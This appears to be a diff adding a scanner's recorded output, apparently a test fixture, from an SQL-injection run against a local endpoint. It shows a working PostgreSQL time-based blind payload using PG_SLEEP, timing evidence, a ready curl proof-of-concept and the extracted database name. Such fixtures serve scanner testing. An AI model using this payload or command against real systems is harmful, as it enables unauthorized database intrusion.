@@ -1,0 +1,17 @@
+$ sqlex -u 'http://127.0.0.1:8000/pg/time?id=1' -t T -b --flush-session --threads 4 --time-sec 2 --current-db
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: time-based blind
+  Title    : PostgreSQL > 8.1 AND time-based blind (comment)
+  Payload  :  AND 4564=(SELECT 4564 FROM PG_SLEEP(2))
+  Evidence : baseline mean=0.01s stddev=0.00s max=0.01s threshold=1.51s; sleep(0) avg 0.02s, sleep(2) avg 2.02s, sleep(4) 4.02s — delay scales with the injected value
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/time?id=1%20AND%204564%3D%28SELECT%204564%20FROM%20PG_SLEEP%282%29%29'
+
+[INFO] current database: 'public'
+
+[STATS] 167 requests in 43.7s
+
+[exit=0] [wall=43.7s]
